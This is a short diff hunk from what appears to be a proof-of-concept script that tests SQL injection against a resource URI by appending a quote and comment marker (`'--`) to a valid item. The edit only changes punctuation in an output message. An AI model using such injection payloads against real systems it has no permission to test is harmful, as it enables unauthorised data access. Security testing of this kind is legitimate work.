@@ -45,7 +45,7 @@ async def confirm_injection():
     print("=" * 60)
     text, err = await read(f"{RESOURCE_SCHEME}://{VALID_ITEM}'--")
     if text:
-        print(f"[!!!] Injection CONFIRMED — query still returns data: {text}")
+        print(f"[!!!] Injection CONFIRMED, query still returns data: {text}")
         return True
     else:
         print(f"[-] Comment payload failed: {err}")
